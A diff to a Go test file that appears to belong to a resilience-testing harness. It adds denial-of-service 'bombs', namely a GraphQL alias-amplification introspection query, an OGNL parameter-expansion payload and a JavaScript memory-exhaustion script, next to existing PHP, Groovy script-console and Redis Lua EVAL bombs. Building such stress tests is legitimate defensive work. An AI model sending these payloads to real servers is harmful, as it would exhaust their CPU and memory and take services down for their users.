@@ -14,6 +14,7 @@ import (
 	"net/url"
 	"slices"
 	"strings"
+	"sync"
 	"testing"
 	"time"
 
@@ -119,6 +120,9 @@ func bombs() []attack {
 		{name: "php-cpu", attack: web(80, php(`while(1){$i++;}`))},
 		{name: "php-arrays", attack: web(80, php(`$a=[1];while(1){$a=[$a,$a,$a];$b=json_encode($a);$c=serialize($a);$d=print_r($a,true);$e=preg_replace('/(.)/',str_repeat('$1',9999),$b);}`))},
 		{name: "js-lists", attack: web(80, action(`let a=[1];for(let i=0;i<60;i++)a=[a,a];while(1){try{String(a);JSON.stringify(a);'a'.repeat(9999999).padEnd(2**30).replace(/a/g,'bbbbbbbbbb');new Array(2**31).join('ab')}catch(e){}}`))},
+		{name: "js-copies", attack: web(80, action(`const a=Array(60000).fill('x'),f=(...r)=>r;for(;;){const l=[];for(let i=0;i<200;i++){const [...b]=a;l.push(b,f(...a),new Set(a),Array.of(...a))}}`))},
+		{name: "graphql-names", attack: attack{do: names}},
+		{name: "ognl-names", attack: web(80, string(request("/", "application/json", `{"redirect:${`+strings.Repeat("#parameters.a ", 40_000)+`}":"","a":"`+strings.Repeat("A", 1_000_000)+`"}`)))},
 		{name: "groovy", attack: web(8081, form("/scriptText", "script", `def d=[];for(i in 1..60)d=[d,d];while(true){try{def s='ab,'*2000000;s.replaceAll('(a)','$1$1$1$1$1$1$1$1'*1000);d.toString();s.toList()}catch(Throwable t){}}`))},
 		{name: "lua", attack: web(6379, resp("EVAL", `while true do pcall(function() local s=('a'):rep(9000000) local t={} for i=1,1e9 do t[i]=s..i end end) pcall(function() local s=('ab'):rep(900000) s=s:gsub('a',s) s=string.format('%99s',s):rep(1e9) end) end`, "0"))},
 		{name: "mongo-lookup", attack: attack{do: lookups}},
@@ -162,6 +166,21 @@ func manySymbols() string {
 func rayJob(py string) string {
 	b, _ := json.Marshal(map[string]string{"entrypoint": "python3 -c '" + py + "'"})
 	return strings.Replace(string(request("/api/jobs/", "application/json", string(b))), "\r\n\r\n", "\r\nConnection: close\r\n\r\n", 1)
+}
+
+// names asks a GraphQL server for all its types four hundred times, and for each under a long name of its own. There is
+// one of these addresses.
+func names(ctx context.Context, a *arena) {
+	var q strings.Builder
+	for i := range 400 {
+		fmt.Fprintf(&q, "a%d:types{...F} ", i)
+	}
+	body := `{"query":"{__schema{` + q.String() + `}} fragment F on __Type{` + strings.Repeat("z", 50_000) + `:kind}"}`
+	var all sync.WaitGroup
+	for _, at := range []string{"/graphql", "/api/graphql", "/graphql/v1", "/v1/graphql"} {
+		all.Go(func() { post(4, 3, 80, request(at, "application/json", body))(ctx, a) })
+	}
+	all.Wait()
 }
 
 func php(src string) string {
